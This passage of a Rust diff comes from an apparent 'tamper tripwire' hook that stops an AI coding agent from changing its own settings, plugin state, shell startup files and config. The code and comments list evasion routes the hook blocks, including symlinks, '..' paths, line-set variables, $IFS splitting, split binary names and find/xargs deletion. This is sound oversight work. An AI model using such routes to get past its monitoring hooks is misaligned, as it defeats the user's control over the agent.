+                Some(_) => return false,
+                None => return PLUGIN_PARTS.iter().any(|name| could_be(part, name)),
+            }
+        }
+        true
+    };
+    (top..comps.len())
+        .filter(|&start| leads(&comps[start + 1..]))
+        .map(|start| comps[..=start].join("/"))
         .collect()
 }
 
@@ -1674,7 +3001,8 @@ pub fn own_files_write(targets: &[&str], cwd: &Path) -> Decision {
             literal_in(raw, cwd, &homes),
             literal_landing(raw, cwd, &homes),
         ];
-        let mut own = paths.into_iter().flatten();
+        let worst = literal_unplaced(raw, cwd, &homes);
+        let mut own = paths.into_iter().flatten().chain(worst);
         let own = own.find_map(|p| surface_of(&p, cwd, &homes).filter(|s| s.is_own()));
         if let Some(s) = own {
             let shown: String = raw.chars().take(160).collect();
@@ -1717,7 +3045,11 @@ pub fn content_guarded(raw: &str, cwd: &Path) -> bool {
         });
         rc || classify_path(path, &homes).is_some()
     };
-    guarded(&path) || literal_landing(raw, cwd, &homes).is_some_and(|real| guarded(&real))
+    guarded(&path)
+        || literal_landing(raw, cwd, &homes).is_some_and(|real| guarded(&real))
+        || literal_unplaced(raw, cwd, &homes)
+            .iter()
+            .any(|place| guarded(place))
 }
 
 /// [`decide_file`] over several targets (an `apply_patch` patch's files), resolving the
@@ -1743,6 +3075,140 @@ pub fn decide_paths(targets: &[&str], cwd: &Path, protected: &Protected) -> Deci
         }
     }
     Decision::Defer
+}
+
+/// Most readings [`with_line_values`] makes with every combination of the values the line gives
+/// its own variables. Each is a scan of the whole line.
+const MAX_LINE_READINGS: usize = 16;
+
+/// Judge with `check` each reading of `posix`, the POSIX reading of `command`, with the line's own
+/// variables spelled out in place of `$NAME` and `${NAME}`: each value an assignment or a `for`
+/// loop gives them ([`shell::lists`]), in every reading of the temporary folder's variables
+/// ([`shell::with_temp_readings`]: `D=${TMP:-$HOME/x}`). Every combination of the values, up to
+/// [`MAX_LINE_READINGS`]. Past it, the words at their worst: a variable with more than one value,
+/// each a single name, stands for any name (`*`, matched against the names where it is); and past
+/// the cap still, each value of a variable that holds folders is read on its own, the others like
+/// it as written, a part the hook does not know. The first reason `check` gives.
+fn with_line_values(
+    command: &str,
+    posix: &str,
+    budget: &mut Budget,
+    mut check: impl FnMut(&str, &mut Budget) -> Result<Option<String>, TooComplex>,
+) -> Result<Option<String>, TooComplex> {
+    if !posix.contains('$') {
+        return Ok(None);
+    }
+    let given = line_values(command, posix, budget)?;
+    let counts: Vec<usize> = given.iter().map(|(_, values)| values.len()).collect();
+    let within = |each: &dyn Fn(usize) -> bool| {
+        (0..counts.len())
+            .filter(|&i| each(i))
+            .try_fold(1usize, |all, i| {
+                all.checked_mul(counts[i])
+                    .filter(|&all| all <= MAX_LINE_READINGS)
+            })
+    };
+    let any_name: Vec<bool> = match within(&|_| true) {
+        Some(_) => vec![false; given.len()],
+        None => given
+            .iter()
+            .map(|(_, values)| values.len() > 1 && values.iter().all(|v| one_name(v)))
+            .collect(),
+    };
+    // A reading: each variable's value in it, or `None` to leave it as written.
+    let mut read = |pick: &[Option<&str>], budget: &mut Budget| {
+        // Twice over, for a value that names another of them.
+        let put = |text: String| {
+            given
+                .iter()
+                .zip(pick)
+                .fold(text, |text, ((name, _), value)| match value {
+                    Some(value) => put_variable(&text, name, value),
+                    None => text,
+                })
+        };
+        let text = put(put(posix.to_string()));
+        budget.spend(text.len())?;
+        match text == posix {
+            true => Ok(None),
+            false => check(&text, budget),
+        }
+    };
+    match within(&|i| !any_name[i]) {
+        Some(all) => {
+            for mut k in 0..all {
+                let mut pick = Vec::with_capacity(given.len());
+                for ((_, values), &any) in given.iter().zip(&any_name) {
+                    if any {
+                        pick.push(Some("*"));
+                        continue;
+                    }
+                    pick.push(Some(values[k % values.len()].as_str()));
+                    k /= values.len();
+                }
+                if let Some(reason) = read(&pick, budget)? {
+                    return Ok(Some(reason));
+                }
+            }
+        }
+        None => {
+            for at in (0..given.len()).filter(|&i| !any_name[i] && counts[i] > 1) {
+                for value in &given[at].1 {
+                    let pick: Vec<Option<&str>> = (0..given.len())
+                        .map(|i| {
+                            if i == at {
+                                Some(value.as_str())
+                            } else if any_name[i] {
+                                Some("*")
+                            } else if counts[i] == 1 {
+                                Some(given[i].1[0].as_str())
+                            } else {
+                                None
+                            }
+                        })
+                        .collect();
+                    if let Some(reason) = read(&pick, budget)? {
+                        return Ok(Some(reason));
+                    }
+                }
+            }
+        }
+    }
+    Ok(None)
+}
+
+/// Each variable the line itself gives a value that `posix` uses ([`linevalues::assigned`]), with
+/// those values as a word reads them, lowercased, each in every reading of the temporary folder's
+/// variables ([`shell::with_temp_readings`]: `D=${TMP:-$HOME/x}`).
+fn line_values(
+    command: &str,
+    posix: &str,
+    budget: &mut Budget,
+) -> Result<Vec<(String, Vec<String>)>, TooComplex> {
+    budget.spend(command.len())?;
+    let mut given: Vec<(String, Vec<String>)> = Vec::new();
+    let mut seen: HashSet<(usize, String)> = HashSet::new();
+    for (name, value) in linevalues::assigned(command) {
+        let name = name.to_lowercase();
+        if value.starts_with('(') || !uses_variable(posix, &name) {
+            continue;
+        }
+        let at = match given.iter().position(|(n, _)| *n == name) {
+            Some(at) => at,
+            None => {
+                given.push((name, Vec::new()));
+                given.len() - 1
+            }
+        };
+        for reading in shell::with_temp_readings(&value) {
+            budget.spend(reading.len())?;
+            let reading = reading.to_lowercase().replace(['\'', '"', '\\'], "");
+            if seen.insert((at, reading.clone())) {
+                given[at].1.push(reading);
+            }
+        }
+    }
+    Ok(given)
 }
 
 /// `safe-ai-skill${IFS}allow`: `$IFS` (and `${IFS…}`, closing within 64 characters) splits
@@ -1778,6 +3244,17 @@ fn ifs_as_space(text: &str) -> String {
     out
 }
 
+/// Which reading of a command [`check_text`] scans.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum Reading {
+    /// The command as written: its POSIX or its Windows reading.
+    Written,
+    /// The command with its own variables' values in place ([`with_line_values`]). Only for the
+    /// paths it names: the binary's runs are judged as written, where tier Off keeps only the
+    /// direct form, not a name split over a variable (`B=safe-ai-; ${B}skill …`, [`codes`]).
+    LineValues,
+}
+
 /// Scan one reading of a command. `Some(reason)` means deny. `plain_cwd` keeps
 /// [`session_cwd_is_plain`] for the command's other reading.
 fn check_text(
@@ -1786,6 +3263,7 @@ fn check_text(
     runs: &mut BinaryRuns,
     plain_cwd: &mut Option<bool>,
     budget: &mut Budget,
+    reading: Reading,
 ) -> Result<Option<String>, TooComplex> {
     runs.used.clear();
     let toks = tokenize(text);
@@ -1853,7 +3331,8 @@ fn check_text(
                 // substitution that computed it. A command that runs only inert programs never
                 // runs the binary: there the name is text.
                 let starts = [Some(i + 1), subst_ends[i].map(|j| j + 1)];
-                for start in starts.into_iter().flatten() {
+                let judged = (reading == Reading::Written).then_some(starts);
+                for start in judged.into_iter().flatten().flatten() {
                     if let Some(sub) = toks.get(start..).and_then(mutating_invocation) {
                         if !runs.inert(protected, budget)? {
                             return Ok(Some(subcommand_reason(&sub)));
@@ -2767,6 +4246,18 @@ fn in_plugin_cache(comps: &[&str]) -> bool {
         })
 }
 
+/// Whether `path` reaches a project's state (`.safe-ai-skill/<state>`, [`protected_kind`]) through
+/// a part of it spelled out (`.s*/tier.json`, `.safe-ai-skill/*`, `*/tier.json`), not through two
+/// that may be any name (`*/*`, `.*/*`), as names the hook cannot know read
+/// ([`secretpath::any_name`]).
+fn spells_project_state(path: &str) -> bool {
+    let bare = |c: &str| is_wildcard(c.strip_prefix('.').unwrap_or(c));
+    let comps: Vec<&str> = path.split('/').collect();
+    comps.windows(2).any(|w| {
+        could_be(w[0], ".safe-ai-skill") && is_state_component(w[1]) && !(bare(w[0]) && bare(w[1]))
+    })
+}
+
 /// A state entry under `.safe-ai-skill/` (stem, `stem.*`, or a glob matching a state name).
 fn is_state_component(c: &str) -> bool {
     if c.contains(GLOB) {
@@ -2968,8 +4459,18 @@ fn path_candidates(target: &str, cwd: &Path, protected: &Protected) -> Vec<Strin
     if let Some(real) = resolve_existing(&absolute) {
         candidates.push(real.to_string_lossy().into_owned());
     }
-    if let Some(landed) = crate::localfs::landing(&rooted).into_moved() {
-        candidates.push(landed.to_string_lossy().into_owned());
+    let landed = crate::localfs::landing_of(&rooted);
+    // A file tool makes no link: where a `..` lands is not known only past what the kernel takes or
+    // the run's lookups, and then the rest counts where it could be protected.
+    let worst = landed.over_cap || crate::localfs::lookups_spent();
+    if let Landing::Unknown { tail } = &landed.landing {
+        if worst {
+            candidates.extend(unplaced(tail, protected));
+        }
+    }
+    // Where it lands, a link to what is not there yet taken from where it points.
+    if let Some(place) = landed.into_place() {
+        candidates.push(place.to_string_lossy().into_owned());
     }
     candidates
 }
@@ -3039,6 +4540,18 @@ fn path_reason(target: &str, kind: Kind) -> String {
     )
 }
 
+/// The reason for removing or moving away `target`, a folder that holds protected state of `kind`
+/// ([`own_below`]).
+fn holds_reason(target: &str, kind: Kind) -> String {
+    let shown: String = target.chars().take(160).collect();
+    format!(
+        "safe-ai-skill tamper tripwire: `{shown}` leads to a folder that holds {}, which an agent \
+         may not remove or move away (directly, through a script, or via a symlink). If the change \
+         is really needed, ask the user to make it themselves in their own terminal.",
+        kind.describe()
+    )
+}
+
 // ---------------------------------------------------------------------------------------------
 // Content-aware tamper checks: what a write makes a settings or hook-bearing file say.
 // ---------------------------------------------------------------------------------------------
@@ -3093,10 +4606,14 @@ const LIFECYCLE_SCRIPTS: &[&str] = &[
 ];
 
 /// Byte needles one of which a Bash command must hold (ASCII case-insensitively) before
-/// [`decide_bash_writes`] parses it.
+/// [`decide_bash_writes`] parses it. A file this guard knows by its name may be reached through a
+/// link whose name says nothing ([`names_guarded`]): its own name is a needle too.
 const BASH_NEEDLES: &[&str] = &[
     ".claude",
     "settings",
+    "config",
+    "policy.yaml",
+    "installed_plugins",
     ".git",
     "hooks",
     ".mcp",
@@ -3365,7 +4882,29 @@ fn literal_rooted(raw: &str, dir: &Path, homes: &ConfigHomes) -> Option<PathBuf>
 /// ([`crate::localfs::landing`]): a client that hands the path on as it is (Codex's `apply_patch`)
 /// writes there, not where [`literal_in`] folds it.
 fn literal_landing(raw: &str, dir: &Path, homes: &ConfigHomes) -> Option<PathBuf> {
-    crate::localfs::landing(&literal_rooted(raw, dir, homes)?).into_moved()
+    crate::localfs::landing_of(&literal_rooted(raw, dir, homes)?).into_place()
+}
+
+/// Where the file tool path `raw`, in `dir`, may be when a `..` in it cannot be placed because it
+/// runs past what the kernel takes or the run's lookups: the rest after it in a folder that cannot
+/// be placed, in a `.claude` folder, and in the home and the config dir, as for a Bash write
+/// ([`Places::resolve`]). Empty otherwise: a file tool makes no link.
+fn literal_unplaced(raw: &str, dir: &Path, homes: &ConfigHomes) -> Vec<PathBuf> {
+    let Some(rooted) = literal_rooted(raw, dir, homes) else {
+        return Vec::new();
+    };
+    let landed = crate::localfs::landing_of(&rooted);
+    let worst = landed.over_cap || crate::localfs::lookups_spent();
+    match landed.landing {
+        Landing::Unknown { tail } if worst => {
+            let unplaced = Path::new("/?");
+            let mut out = vec![unplaced.join(&tail), unplaced.join(".claude").join(&tail)];
+            let places = [&homes.home, &homes.config_dir].into_iter().flatten();
+            out.extend(places.map(|place| place.join(&tail)));
+            out
+        }
+        _ => Vec::new(),
+    }
 }
 
 /// `input` with each path of a file tool where the system takes it ([`literal_landing`]), when a
@@ -3555,6 +5094,50 @@ fn is_under(rel: &str, dir: &str) -> bool {
         .is_some_and(|r| r.is_empty() || r.starts_with('/'))
 }
 
+thread_local! {
+    /// The places [`spellings_of`] resolved, and where their links lead.
+    static RESOLVED_ROOTS: std::cell::RefCell<Vec<(PathBuf, Option<PathBuf>)>> =
+        const { std::cell::RefCell::new(Vec::new()) };
+}
+
+/// Most places [`RESOLVED_ROOTS`] keeps: the home and the config dir, and a few more.
+const MAX_RESOLVED_ROOTS: usize = 8;
+
+/// `root` as given and, when it reads otherwise, where its links lead: a path resolved through a
+/// link (`$TMPDIR/h/.zshrc`, or `~/link/../.zshrc` where the system takes it) spells the home the
+/// second way when `HOME` itself is spelled through one.
+fn spellings_of(root: &Path) -> Vec<PathBuf> {
+    let known = RESOLVED_ROOTS.with(|roots| {
+        let roots = roots.borrow();
+        roots
+            .iter()
+            .find(|(given, _)| given == root)
+            .map(|(_, real)| real.clone())
+    });
+    let real = known.unwrap_or_else(|| {
+        // One that is not there is looked up again: it may be made later.
+        let real = crate::localfs::canonicalize(root).ok()?;
+        let real = (real != root).then_some(real);
+        RESOLVED_ROOTS.with(|roots| {
+            let mut roots = roots.borrow_mut();
+            if roots.len() >= MAX_RESOLVED_ROOTS {
+                roots.remove(0);
+            }
+            roots.push((root.to_path_buf(), real.clone()));
+        });
+        real
+    });
+    std::iter::once(root.to_path_buf()).chain(real).collect()
+}
+
+/// `norm` relative to the home, as given or where its links lead ([`spellings_of`]).
+fn home_rel<'a>(norm: &'a str, homes: &ConfigHomes) -> Option<&'a str> {
+    let home = homes.home.as_deref()?;
+    spellings_of(home)
+        .into_iter()
+        .find_map(|home| rel_to(norm, &home))
+}
+
 /// `norm` relative to `root` (both normalised), when below it.
 fn rel_to<'a>(norm: &'a str, root: &Path) -> Option<&'a str> {
     let root = normalize_path(&root.to_string_lossy());
@@ -3583,16 +5166,18 @@ fn surface(norm: &str, cwd: &Path, homes: &ConfigHomes) -> Option<Surface> {
     {
         return Some(Surface::NextBuild);
     }
-    if let Some(rel) = homes.home.as_deref().and_then(|h| rel_to(norm, h)) {
+    if let Some(rel) = home_rel(norm, homes) {
         if NEXT_BUILD_FILES.contains(&rel) || NEXT_BUILD_DIRS.iter().any(|d| is_under(rel, d)) {
             return Some(Surface::NextBuild);
         }
     }
+    // Each as given and where its links lead ([`spellings_of`]).
     let roots = homes
         .home
         .iter()
         .map(|h| h.join(".claude"))
-        .chain(homes.config_dir.clone());
+        .chain(homes.config_dir.clone())
+        .flat_map(|root| spellings_of(&root));
     for root in roots {
         if let Some(rel) = rel_to(norm, &root) {
             if let Some(s) = plugin_surface(rel, &root) {
@@ -3784,11 +5369,11 @@ fn surface_verdict(s: Surface, touch: &Touch, tier: Tier) -> Option<Verdict> {
     })
 }
 
-/// Whether `path` is a file of [`RC_ADDITIONS`] in the home, or one below [`RC_ADDITIONS_DIR`].
+/// Whether `path` is a file of [`RC_ADDITIONS`] in the home, or one below [`RC_ADDITIONS_DIR`]:
+/// the home as given or where its links lead ([`home_rel`]).
 fn rc_file(path: &Path, homes: &ConfigHomes) -> bool {
     let norm = normalize_path(&path.to_string_lossy());
-    let rel = homes.home.as_deref().and_then(|h| rel_to(&norm, h));
-    rel.is_some_and(|rel| {
+    home_rel(&norm, homes).is_some_and(|rel| {
         RC_ADDITIONS.contains(&rel)
             || rel
                 .strip_prefix(RC_ADDITIONS_DIR)
@@ -3874,9 +5459,19 @@ fn rc_line_write(
     let Op::Write(content) = &touch.op else {
         return None;
     };
-    // After a `cd` the parser may not be sure of, a path may also be an ordinary file.
-    let (rc, others): (Vec<&PathBuf>, Vec<&PathBuf>) =
-        touch.paths.iter().partition(|path| rc_file(path, homes));
+    // After a `cd` the parser may not be sure of, a path may also be an ordinary file. A spelling
+    // through a link of the same startup file is that file.
+    let rc_name = |path: &Path| {
+        let name = path
+            .file_name()
+            .map(|n| n.to_string_lossy().to_ascii_lowercase());
+        name.is_some_and(|name| names_guarded(&name))
+    };
+    let reached = |path: &&PathBuf| {
+        rc_file(path, homes)
+            || (rc_name(path) && resolve_existing(path).is_some_and(|real| rc_file(&real, homes)))
+    };
+    let (rc, others): (Vec<&PathBuf>, Vec<&PathBuf>) = touch.paths.iter().partition(reached);
     let surface = others
         .iter()
         .any(|path| surface_of(path, cwd, homes).is_some());
@@ -5434,6 +7029,13 @@ struct Places {
     vars: Vec<(String, String)>,
     /// Variables the line gives several values (`for f in a b`).
     lists: Vec<(String, Vec<String>)>,
+    /// The parts the line makes ([`secretpath::Made`]): a path through one is taken at its worst.
+    made: secretpath::Made,
+    /// The project: where the line starts.
+    project: PathBuf,
+    /// A command of the line could make a link: only then is a `..` after a part that is not there
+    /// taken at its worst, or past the run's lookups.
+    may_link: bool,
 }
 
 /// Most directories [`Places`] follows through a chain of `cd`s (see [`Places::cd`]).
@@ -5451,19 +7053,22 @@ impl Places {
                     continue;
                 };
                 // As the kernel takes a `..` after a link, and as the text folds: both count.
-                match crate::localfs::landing(&rooted) {
+                let landed = crate::localfs::landing_of(&rooted);
+                let worst = self.unknown_counts() || landed.over_cap;
+                out.extend(landed.pointed.clone());
+                match landed.landing {
                     Landing::Moved(real) => out.push(real),
                     // A `..` after a part that is not there yet leads wherever a link the line
                     // makes there points: the rest counts in a folder that cannot be placed (`/?`,
                     // as below), in a `.claude` folder, and in the home and the config dir.
-                    Landing::Unknown { tail } => {
+                    Landing::Unknown { tail } if worst => {
                         let unplaced = Path::new("/?");
                         out.push(unplaced.join(&tail));
                         out.push(unplaced.join(".claude").join(&tail));
                         let places = [&homes.home, &homes.config_dir].into_iter().flatten();
                         out.extend(places.map(|place| place.join(&tail)));
                     }
-                    Landing::Plain => {}
+                    Landing::Unknown { .. } | Landing::Plain => {}
                 }
                 out.push(lexical_path(&rooted));
             }
@@ -5471,8 +7076,57 @@ impl Places {
                 out.push(PathBuf::from("/?").join(raw));
             }
         }
+        out.extend(self.linked(raw, homes));
         out.dedup();
         out
+    }
+
+    /// The places `raw` names with the longest part of each that is there resolved where its links
+    /// lead ([`secretpath::resolved_prefix`]): `$TMPDIR/h/.zshrc`, with `h` a link to the home, is
+    /// the home's `.zshrc`. The temporary folder's variables count as each folder they may name,
+    /// the hook's own and Claude Code's ([`hook_temp_spellings`]). Only for a word whose last part
+    /// names a file this guard knows by its name ([`names_guarded`]) or that holds a pattern.
+    fn linked(&self, raw: &str, homes: &ConfigHomes) -> Vec<PathBuf> {
+        let last = raw.trim_end_matches('/').rsplit('/').next().unwrap_or(raw);
+        let named = names_guarded(&last.to_ascii_lowercase());
+        if !(named || raw.contains(['*', '?', '['])) {
+            return Vec::new();
+        }
+        let mut spellings = self.spellings(raw);
+        for text in hook_temp_spellings(raw, &self.vars) {
+            push_new(&mut spellings, text);
+        }
+        let mut out = Vec::new();
+        for spelling in &spellings {
+            for dir in &self.known {
+                let Some(rooted) = rooted_in(spelling, dir, homes) else {
+                    continue;
+                };
+                let path = lexical_path(&rooted);
+                // Through a part the line makes, the rest may be anywhere: as for a `..` after a
+                // part that is not there ([`Places::resolve`]).
+                if let Some(rest) = self.made.rest(&path) {
+                    let unplaced = Path::new("/?");
+                    out.push(unplaced.join(&rest));
+                    out.push(unplaced.join(".claude").join(&rest));
+                    let places = [&homes.home, &homes.config_dir].into_iter().flatten();
+                    out.extend(places.map(|place| place.join(&rest)));
+                }
+                out.extend(secretpath::resolved_prefix(&path));
+                // A pattern's matches, each where its links lead (`h?/.zshrc`).
+                let spelled = path.to_string_lossy();
+                if targets::is_pattern(&spelled) {
+                    out.extend(secretpath::pattern_readings(&spelled, None));
+                }
+            }
+        }
+        out
+    }
+
+    /// Whether a `..` after a part that is not there counts at its worst: where a command of the
+    /// line could make a link there, or once the run's lookups are spent.
+    fn unknown_counts(&self) -> bool {
+        self.may_link || crate::localfs::lookups_spent()
     }
 
     /// Whether `raw` names a variable the line gives several values.
@@ -5508,7 +7162,7 @@ impl Places {
     /// known, or is several paths.
     fn where_now(&self, raw: &str, homes: &ConfigHomes) -> Option<PathBuf> {
         let rooted = self.rooted_now(raw, homes)?;
-        let physical = crate::localfs::landing(&rooted).into_moved();
+        let physical = crate::localfs::landing_of(&rooted).into_place();
         Some(physical.unwrap_or_else(|| lexical_path(&rooted)))
     }
 
@@ -5548,15 +7202,24 @@ impl Places {
         match target {
             Some(w) => {
                 let text = expand_vars(&w.text, &self.vars).filter(|text| one_word(w, text));
-                // As the shell's own `cd` takes it, and as `cd -P` does.
+                // As the shell's own `cd` takes it, and as `cd -P` does: where a `..` after a link
+                // lands, and where the folder's links lead.
+                let mut unplaced = false;
+                let unknown_counts = self.unknown_counts();
                 let mut next: Vec<PathBuf> = match text {
                     Some(text) => self
                         .known
                         .iter()
                         .filter_map(|d| rooted_in(&text, d, homes))
                         .flat_map(|path| {
-                            let physical = crate::localfs::landing(&path).into_moved();
-                            [Some(lexical_path(&path)), physical]
+                            let landed = crate::localfs::landing_of(&path);
+                            let worst = unknown_counts || landed.over_cap;
+                            unplaced |= worst && landed.landing.is_unknown();
+                            let folded = lexical_path(&path);
+                            let real = crate::localfs::canonicalize(&folded)
+                                .ok()
+                                .filter(|real| !secretpath::same_spelled(real, &folded));
+                            [Some(folded), landed.into_place(), real]
                         })
                         .flatten()
                         .collect(),
@@ -5566,6 +7229,15 @@ impl Places {
                     self.unknown = true;
                     let tail = shell::literal_tail(&w.text);
                     next.extend(tail.map(|t| lexical_path(&Path::new("/?").join(t))));
+                }
+                // A folder the hook cannot place, or a `..` after a part that is not there, may be
+                // anywhere: a later relative path counts as in each worst folder, the home, the
+                // config dir, the project and `/`.
+                if self.unknown || unplaced {
+                    self.unknown = true;
+                    next.extend(homes.home.iter().chain(&homes.config_dir).cloned());
+                    next.push(self.project.clone());
+                    next.push(PathBuf::from("/"));
                 }
                 for dir in next {
                     if !self.known.contains(&dir) {
@@ -5694,6 +7366,50 @@ fn through_temp_link(raw: &str, vars: &[(String, String)]) -> Vec<String> {
         Some(text)
     });
     texts.collect()
+}
+
+/// `raw` with each temporary folder's variable it names read as each folder that variable may name
+/// in a command ([`shell::temp_readings`]: the hook's own and Claude Code's temporary folders), the
+/// others from `vars`: where a link in one leads is looked up ([`Places::linked`]). [`target_vars`]
+/// has `TMPDIR` stand for `/tmp` elsewhere; one the line sets itself is not the hook's.
+fn hook_temp_spellings(raw: &str, vars: &[(String, String)]) -> Vec<String> {
+    let stands_in = |name: &&str| vars.iter().any(|(n, v)| n == name && v == shell::TEMP_DIR);
+    let names = shell::TEMP_VARS.iter().copied();
+    let names: Vec<&str> = names
+        .filter(|name| raw.contains(name))
+        .filter(stands_in)
+        .collect();
+    let mut out = Vec::new();
+    for name in names {
+        for value in shell::temp_readings(name).into_iter().flatten() {
+            let given = (name.to_string(), value);
+            let vars: Vec<(String, String)> = vars.iter().cloned().chain([given]).collect();
+            if let Some(text) = expand_vars(raw, &vars) {
+                push_new(&mut out, text);
+            }
+        }
+    }
+    out
+}
+
+/// Whether `name`, the last part of a word (lowercase), names a file this guard knows by its name:
+/// a Claude Code settings file, a project's `policy.yaml`, a git or cargo `config`, an
+/// `.mcp.json`, a `package.json`, a file that runs on the next shell, cargo, git or login
+/// ([`NEXT_BUILD_FILES`]), an administrator's managed settings, or Claude Code's list of
+/// installed plugins. A file known by the folder it is in (a hook script, an agent) is not one.
+fn names_guarded(name: &str) -> bool {
+    const NAMED: &[&str] = &[
+        "settings.json",
+        "settings.local.json",
+        "policy.yaml",
+        "config.worktree",
+        ".mcp.json",
+        "package.json",
+        "managed-settings.json",
+        "installed_plugins.json",
+    ];
+    let last = |file: &&str| file.rsplit('/').next() == Some(name);
+    NAMED.contains(&name) || NEXT_BUILD_FILES.iter().chain(RC_ADDITIONS).any(last)
 }
 
 /// The variables a Bash target may name, for [`expand_vars`].
@@ -6381,15 +8097,27 @@ pub fn decide_bash_writes_with(
     let decide = |text: &str, parsed: &shell::Parsed| {
         decide_line_writes(text, parsed, named, cwd, homes, tier, switching)
     };
+    let _lookups = secretpath::Lookups::enter();
     let verdict = decide(command, &parsed);
     if matches!(verdict, Some(Verdict::Deny(_))) {
         return verdict;
     }
-    match reread(command).and_then(|(text, parsed)| decide(&text, &parsed)) {
+    let verdict = match reread(command).and_then(|(text, parsed)| decide(&text, &parsed)) {
         Some(v) => stricter(verdict, v),
         None => verdict,
+    };
+    // More files through links than can be looked up: one left unread may be guarded.
+    match verdict {
+        None if secretpath::lookups_spent() => Some(Verdict::Ask(TOO_MANY_LINKS.to_string())),
+        verdict => verdict,
     }
 }
+
+/// Why a line that writes more files through links than can be looked up asks.
+const TOO_MANY_LINKS: &str =
+    "safe-ai-skill tamper tripwire: this command writes more paths through \
+     links than safe-ai-skill can look up, and one of them may be a file that runs code or holds \
+     settings; split it into smaller commands.";
 
 /// `path` as a person writes it: `~/.zshrc`.
 fn shown_path(path: &Path, homes: &ConfigHomes) -> String {
@@ -6426,8 +8154,15 @@ fn decide_line_writes(
         known: vec![lexical_path(cwd)],
         here: Some(lexical_path(cwd)),
         unknown: false,
+        project: lexical_path(cwd),
+        may_link: targets::may_make_links(parsed),
         vars: target_vars(command, cwd, homes),
         lists: shell::lists(parsed),
+        // At tier Off a part the line makes is not taken at its worst.
+        made: match own {
+            true => secretpath::Made::default(),
+            false => secretpath::Made::of(parsed, cwd),
+        },
     };
     let mut touches: Vec<Touch> = Vec::new();
     let mut copies: Vec<folders::Copied> = Vec::new();
@@ -6496,7 +8231,9 @@ fn decide_line_writes(
                 appends: false,
             });
         }
-        for (word, op) in command_touches(&cmd, texts.stdin.get(at).and_then(Stdin::text)) {
+        let stdin = texts.stdin.get(at).and_then(Stdin::text);
+        let feeds = finddelete::feeds_deleter(parsed, at);
+        for (word, op) in command_touches(&cmd, stdin, feeds) {
             let paths = places.resolve(&word.text, homes);
             let listed = |p: &PathBuf| p.to_string_lossy().contains(['*', '?', '[']);
             let appends = matches!(op, Op::Write(Content::Appended(_)));
@@ -7171,12 +8908,30 @@ fn remote_path(operand: &str) -> Option<&str> {
 
 /// The paths one simple command writes, deletes or re-modes (redirects and interpreter code
 /// are read elsewhere).
-/// `stdin` is the text piped into it, when the line shows it.
-fn command_touches(cmd: &SimpleCommand, stdin: Option<&Rc<str>>) -> Vec<(Word, Op)> {
+/// `stdin` is the text piped into it, when the line shows it. `feeds_deleter`: what it prints, an
+/// `xargs` deletes ([`finddelete::feeds_deleter`]).
+fn command_touches(
+    cmd: &SimpleCommand,
+    stdin: Option<&Rc<str>>,
+    feeds_deleter: bool,
+) -> Vec<(Word, Op)> {
     let program = cmd.program();
     let args = cmd.words.get(1..).unwrap_or_default();
     if program == "git" {
         return git_touches(cmd);
+    }
+    // A finder that deletes what it finds (gfind, bfs, busybox find and fd as find), or whose names
+    // an `xargs` deletes, from each start, narrowed by the names that alone decide what it deletes.
+    if let Some(finder) = finddelete::Finder::read(cmd) {
+        let names = finder.only_names(feeds_deleter);
+        return match finder.deletes() || feeds_deleter {
+            true => finder
+                .start_words()
+                .into_iter()
+                .map(|start| (start, Op::Find(names.clone())))
+                .collect(),
+            false => Vec::new(),
+        };
     }
     let mut out: Vec<(Word, Op)> = Vec::new();
     let mut push = |w: &Word, op: Op| out.push((w.clone(), op));
@@ -7269,40 +9024,6 @@ fn command_touches(cmd: &SimpleCommand, stdin: Option<&Rc<str>>) -> Vec<(Word, O
             };
             for w in operands(args) {
                 push(w, Op::Write(content.clone()));
-            }
-        }
-        "find" => {
-            let starts: Vec<&Word> = args
-                .iter()
-                .take_while(|w| !w.text.starts_with(['-', '(', '!']))
-                .collect();
-            let texts: Vec<&str> = args.iter().map(|w| w.text.as_str()).collect();
-            let deletes = texts.contains(&"-delete")
-                || texts.windows(2).any(|w| {
-                    matches!(w[0], "-exec" | "-execdir" | "-ok" | "-okdir")
-                        && matches!(
-                            shell::base_name(w[1]).as_str(),
-                            "rm" | "unlink" | "shred" | "srm"
-                        )
-                });
-            if !deletes {
-                return out;
-            }
-            let names: Vec<String> = texts
-                .windows(2)
-                .filter(|w| matches!(w[0], "-name" | "-iname"))
-                .map(|w| w[1].to_lowercase())
-                .collect();
-            if starts.is_empty() {
-                let mut dot = cmd.words[0].clone();
-                dot.text = ".".to_string();
-                dot.dynamic = false;
-                dot.splits = false;
-                push(&dot, Op::Find(names));
-            } else {
-                for w in starts {
-                    push(w, Op::Find(names.clone()));
-                }
             }
         }
         "truncate" => {
@@ -7500,7 +9221,7 @@ fn git_touches(cmd: &SimpleCommand) -> Vec<(Word, Op)> {
         .into_iter()
         .chain(operands)
         .collect();
-    command_touches(&mv, None)
+    command_touches(&mv, None, false)
 }
 
 /// A `git stash` that takes changes out of the work tree: `push`, `save`, or options alone.
@@ -8492,6 +10213,923 @@ mod tests {
     fn assert_defer(command: &str) {
         let d = bash(command);
         assert_eq!(d, Decision::Defer, "{command}");
+    }
+
+    /// A temporary world for the link readings: a home whose Claude Code plugins' data folder holds
+    /// the data dir, a project, and a temporary folder.
+    #[cfg(unix)]
+    struct LinkWorld {
+        base: PathBuf,
+        home: PathBuf,
+        data: PathBuf,
+        proj: PathBuf,
+        temp: PathBuf,
+    }
+
+    #[cfg(unix)]
+    impl LinkWorld {
+        fn new(name: &str) -> LinkWorld {
+            let stamp = std::time::SystemTime::now()
+                .duration_since(std::time::UNIX_EPOCH)
+                .unwrap()
+                .as_nanos();
+            let base = std::env::temp_dir().join(format!("{name}-{}-{stamp}", std::process::id()));
+            let home = base.join("home");
+            let data = home.join(".claude/plugins/data/safe-ai-skill-stbr");
+            let (proj, temp) = (base.join("proj"), base.join("temp"));
+            let shared = base.join("shared/vendor");
+            for dir in [
+                data.join("sub"),
+                proj.join("src"),
+                proj.join("build"),
+                temp.join("a"),
+                shared.clone(),
+            ] {
+                std::fs::create_dir_all(dir).unwrap();
+            }
+            for (file, text) in [
+                (data.join("key"), "0123"),
+                (data.join("tier.json"), "{}"),
+                (proj.join("src/main.rs"), "fn main() {}"),
+                (temp.join("a/key"), "not ours"),
+                (home.join(".zshrc"), "export PATH=$PATH\n"),
+                (shared.join("a.js"), "a"),
+            ] {
+                std::fs::write(file, text).unwrap();
+            }
+            let plugins = data.parent().unwrap().to_path_buf();
+            for (target, link) in [
+                (plugins, temp.join("p")),
+                (data.clone(), temp.join("ddir")),
+                (data.join("sub"), temp.join("dlink")),
+                (home.clone(), temp.join("h")),
+                (shared, proj.join("vendor")),
